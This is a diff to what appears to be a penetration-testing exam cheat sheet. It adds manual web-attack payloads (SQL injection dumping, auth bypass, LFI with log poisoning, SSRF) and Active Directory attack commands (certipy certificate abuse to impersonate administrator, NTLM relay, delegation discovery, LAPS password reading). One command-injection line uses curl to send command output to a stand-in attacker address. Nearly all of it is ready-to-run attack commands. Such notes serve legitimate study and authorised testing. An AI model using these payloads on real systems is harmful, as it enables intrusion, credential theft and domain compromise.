@@ -16,6 +16,17 @@ feroxbuster -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medi
 ffuf -u http://$IP -H "Host: FUZZ.$DOMAIN" -w subdomains.txt -fs <size>   # vhost
 ```
 
+## Web attacks (manual — sqlmap banned on exam)
+```bash
+?id=1 ORDER BY 3-- -                              # sqli: column count
+?id=-1 UNION SELECT 1,database(),3-- -            # → information_schema → dump
+admin'-- -                                        # auth bypass
+?file=php://filter/convert.base64-encode/resource=index.php   # LFI read source
+?file=../../../../var/log/apache2/access.log      # LFI → log poison (PHP in User-Agent)
+; curl http://YOUR_IP/$(whoami) #                 # command injection (blind/OOB)
+?url=http://127.0.0.1:8080/                       # SSRF → internal-only services
+```
+
 ## SMB
 ```bash
 netexec smb $IP -u '' -p '' --shares --rid-brute
@@ -91,6 +102,11 @@ impacket-GetNPUsers $DOMAIN/ -usersfile users.txt -no-pass -dc-ip $DC # AS-REP (
 evil-winrm -i $IP -u $USER -p "$PASS"        # or -H <NTLM>
 impacket-psexec $DOMAIN/$USER:"$PASS"@$IP
 impacket-secretsdump $DOMAIN/$USER:"$PASS"@$DC           # DCSync / dump
+certipy find -u $USER@$DOMAIN -p "$PASS" -dc-ip $DC -vulnerable -stdout   # AD CS
+certipy req ... -upn administrator@$DOMAIN ; certipy auth -pfx administrator.pfx -dc-ip $DC
+impacket-findDelegation $DOMAIN/$USER:"$PASS" -dc-ip $DC                # delegation
+impacket-ntlmrelayx -tf relay.txt -smb2support   # relay (signing-off hosts)
+ldapsearch -x -H ldap://$DC -D "$USER@$DOMAIN" -w "$PASS" -b "DC=corp,DC=local" "(ms-Mcs-AdmPwd=*)"   # LAPS
 ```
 
 ## Pivoting
